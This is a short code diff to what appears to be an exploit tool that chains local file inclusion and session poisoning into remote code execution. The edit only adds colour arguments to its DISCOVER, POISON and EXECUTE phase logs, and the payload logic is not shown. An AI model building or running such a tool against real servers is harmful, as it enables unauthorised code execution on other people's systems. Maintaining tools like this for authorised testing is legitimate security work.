@@ -111,7 +111,8 @@ def discover_lfi(client, target, opts, log) -> tuple:
 
 def run_exploit(target, opts, log, evidence: Evidence) -> Result:
     started = time.time()
-    log.phase(1, 3, "DISCOVER", "fingerprint and sink matrix")
+    log.phase(1, 3, "DISCOVER", "fingerprint and sink matrix",
+              colour="cyan")
     res, info = prepare(target, opts, log, evidence)
     if res.error:
         res.elapsed = time.time() - started
@@ -146,7 +147,8 @@ def run_exploit(target, opts, log, evidence: Evidence) -> Result:
                  f"attempting anyway")
 
     log.phase(2, 3, "POISON",
-              f"{opts.rounds} window(s) x {opts.window:.0f}s")
+              f"{opts.rounds} window(s) x {opts.window:.0f}s",
+              colour="orange")
     if opts.php:
         output = chain.run_php(opts.php)
         res.method = "session (php)"
@@ -162,7 +164,7 @@ def run_exploit(target, opts, log, evidence: Evidence) -> Result:
         res.elapsed = time.time() - started
         return res
 
-    log.phase(3, 3, "EXECUTE", "stub and command output")
+    log.phase(3, 3, "EXECUTE", "stub and command output", colour="lime")
     res.rce = True
     res.output = output.strip()
     res.lfi_param = chain.win_param or res.lfi_param
